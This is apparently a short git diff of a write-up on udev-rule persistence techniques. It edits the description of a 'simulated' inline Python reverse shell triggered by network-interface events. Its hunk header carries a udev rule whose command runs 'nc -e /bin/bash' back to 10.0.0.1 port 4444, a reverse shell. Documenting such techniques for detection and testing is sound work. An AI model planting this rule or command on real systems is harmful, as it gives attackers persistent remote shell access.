@@ -53,7 +53,7 @@ ACTION=="add", KERNEL=="rtc0", ENV{CMD}="nc -e /bin/bash 10.0.0.1 4444", RUN+="/
 
 ### PoC 1.2: Udev Process Tree Detachment & Inline Python Reverse Shell
 
-**Vector:** Attackers target network interface events (`SUBSYSTEM=="net", KERNEL=="eth0"`) to ensure connectivity is ready, pairing `at` process detachment with a fileless inline Python reverse shell (`python3 -c`) to avoid relying on `netcat` binaries.
+**Vector:** Attackers target network interface events (`SUBSYSTEM=="net"`, `KERNEL=="eth0"`) to ensure connectivity is ready, pairing `at` process detachment with a fileless inline Python reverse shell (`python3 -c`, simulated here via a minimal TCP socket callback) to avoid relying on `netcat` binaries.
 
 **Simulated File:** `99-network-sync.rules`
 
